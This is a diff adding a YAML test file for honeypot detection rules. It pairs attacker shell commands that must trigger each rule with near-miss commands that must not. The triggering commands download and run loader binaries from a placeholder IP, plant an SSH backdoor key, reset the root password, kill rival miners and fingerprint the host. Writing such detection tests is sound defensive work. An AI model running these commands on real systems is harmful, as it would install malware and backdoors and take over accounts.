@@ -1,0 +1,53 @@
+# Hand-written cases for the custom honeypot rules. `match` commands must fire the
+# rule, `no_match` commands are near misses that must not.
+
+- name: multi-arch loader
+  sigma_id: 7c1f2a9e-3d4b-4e8a-9f60-1b2c3d4e5f01
+  match:
+    - "cd /tmp || cd /var/run || cd /mnt || cd /root || cd /; wget http://198.51.100.9/bins.sh; chmod 777 bins.sh; sh bins.sh"
+    - "cd /tmp; curl -O http://198.51.100.9/x86; chmod +x x86; ./x86 ssh.x86"
+    - "cd /dev/shm && tftp -g -r mips 198.51.100.9 && chmod 777 mips && ./mips"
+  no_match:
+    - "cd /tmp && ls -la"
+    - "wget http://example.org/file.tar.gz"
+    - "chmod +x script.sh && ./script.sh"
+
+- name: mdrfckr key campaign
+  sigma_id: 2b6e8d41-5a7c-4f93-8e21-c4d5e6f7a802
+  match:
+    - "cd ~; chattr -ia .ssh; lockr -ia .ssh"
+    - "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr\">>.ssh/authorized_keys && chmod -R go= ~/.ssh"
+  no_match:
+    - "chattr -i /etc/resolv.conf"
+    - "cat ~/.ssh/authorized_keys"
+
+- name: password takeover
+  sigma_id: 9d3a7e15-2c8f-4b06-a1e4-d5f6a7b8c903
+  match:
+    - "echo \"root:Qx7vT2pLm9\"|chpasswd"
+    - "echo 'admin:P4ssw0rd!' | sudo chpasswd"
+    - "echo -e \"newpass\\nnewpass\" | passwd root"
+  no_match:
+    - "passwd"
+    - "cat /etc/passwd"
+    - "chpasswd --help"
+
+- name: competitor killing
+  sigma_id: 4e8b1c26-7f3d-4a59-b2c7-e8f9a0b1cd04
+  match:
+    - "pkill -9 xmrig; pkill -9 kinsing; pkill -9 kdevtmpfsi"
+    - "ps aux | grep -v grep | grep 'minerd' | awk '{print $2}' | xargs kill -9"
+    - "killall -9 sysupdate networkservice"
+  no_match:
+    - "pkill -HUP nginx"
+    - "ps aux | grep xmrig"
+
+- name: host fingerprinting
+  sigma_id: 6a2f9c37-8e4d-4b10-93d8-f0a1b2c3de05
+  match:
+    - "cat /proc/cpuinfo | grep name | wc -l; free -m | grep Mem | awk '{print $2}'; uname -m"
+    - "nproc && uname -a && crontab -l"
+  no_match:
+    - "uname -a"
+    - "cat /proc/cpuinfo"
+    - "free -m"
